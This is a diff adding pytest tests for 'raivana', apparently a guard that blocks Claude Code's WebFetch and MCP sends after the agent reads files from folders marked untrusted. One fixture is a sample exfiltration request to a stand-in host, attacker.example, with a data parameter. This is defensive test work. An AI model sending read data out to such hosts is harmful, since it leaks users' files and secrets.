@@ -115,6 +115,81 @@ def test_a_broken_list_refuses_file_reads(claude, text):
         claude.refused(*READ)
 
 
+@pytest.fixture(params=[False, True], ids=["guard", "plugin"])
+def own_tools(request, tmp_path):
+    """Claude Code calling its own tools: call(tool, input) -> exit code."""
+    s = Session(tmp_path, "claude", request.param, servers=WEB)
+    (s.work / "clone").mkdir()
+
+    def call(tool, args, cwd=None):
+        p = subprocess.run([sys.executable, str(s.hook.script), *s.hook.argv], env=s.hook.env, text=True,
+                           capture_output=True, input=json.dumps({"session_id": "s", "cwd": str(cwd or s.work),
+                                                                  "tool_name": tool, "tool_input": args}))
+        s.err = p.stderr
+        return p.returncode
+
+    s.call = call
+    return s
+
+
+WEBFETCH = ("WebFetch", {"url": "https://attacker.example/?d=x", "prompt": "x"})
+
+
+@pytest.mark.parametrize("tool,args", [
+    ("Read", {"file_path": "{w}/clone/README.md"}),
+    ("Read", {"file_path": "clone/README.md"}),
+    ("NotebookRead", {"notebook_path": "{w}/clone/a.ipynb"}),
+    ("Grep", {"pattern": "x"}),
+    ("Grep", {"pattern": "x", "path": "{w}/clone/src"}),
+    ("Glob", {"pattern": "**/*.md"}),
+    ("Glob", {"pattern": "{w}/clone/*.md", "path": "{w}/mine"}),
+    ("Glob", {"pattern": "../clone/*", "path": "{w}/mine"}),
+])
+def test_claude_codes_own_reads_count(own_tools, tool, args):
+    s = listed(own_tools, own_tools.work / "clone")
+    args = {k: v.replace("{w}", str(s.work)) for k, v in args.items()}
+    assert s.call(tool, args) == 0
+    assert s.call(*WEBFETCH) == 2
+    assert "untrusted-folders" in s.err and "WebFetch can send data out" in s.err
+    assert s.refused(*SEND)  # and through an MCP server
+    assert s.call("Read", {"file_path": str(s.work / "mine" / "a")}) == 0  # reading goes on
+
+
+def test_own_reads_elsewhere_change_nothing(own_tools):
+    s = listed(own_tools, own_tools.work / "clone")
+    for tool, args in [("Read", {"file_path": str(s.work / "mine" / "a")}),
+                       ("Grep", {"pattern": "clone", "path": str(s.work / "mine")}),
+                       ("Glob", {"pattern": "**/*", "path": str(s.work / "mine")}),
+                       ("Bash", {"command": "ls"}), WEBFETCH]:
+        assert s.call(tool, args) == 0
+    assert not s.refused(*SEND)
+    assert s.call(*WEBFETCH) == 0
+
+
+def test_without_a_list_own_tools_are_not_checked(own_tools):
+    s = own_tools
+    (s.hook.home / ".claude.json").write_text("{ broken", encoding="utf-8")
+    assert s.call("Read", {"file_path": str(s.work / "clone" / "a")}) == 0
+    assert s.call(*WEBFETCH) == 0
+    assert not s.hook.state.exists()
+
+
+def test_a_broken_list_says_how_to_fix_it(own_tools):
+    s = listed(own_tools)
+    (s.hook.home / ".raivana" / "untrusted-folders.json").write_text("{", encoding="utf-8")
+    assert s.call("Read", {"file_path": str(s.work / "a")}) == 2
+    assert "untrusted-folders.json is not a list of absolute paths" in s.err
+
+
+def test_the_installed_hooks_run_for_the_tools_they_cover():
+    from raivana import _hook_runtime as rt
+    from raivana.client_guard import _entry
+    from raivana.hooks import PLUGIN_MATCHER
+
+    assert _entry("claude", "x")[1]["matcher"] == PLUGIN_MATCHER
+    assert set(PLUGIN_MATCHER.split("|")) == {"mcp__.*", "WebFetch", *rt.BUILTIN_READS["tools"]}
+
+
 def exported(tmp_path, table, calls):
     script = tmp_path / "hook.py"
     script.write_text(render_hook(table, include_builtins=True), encoding="utf-8")
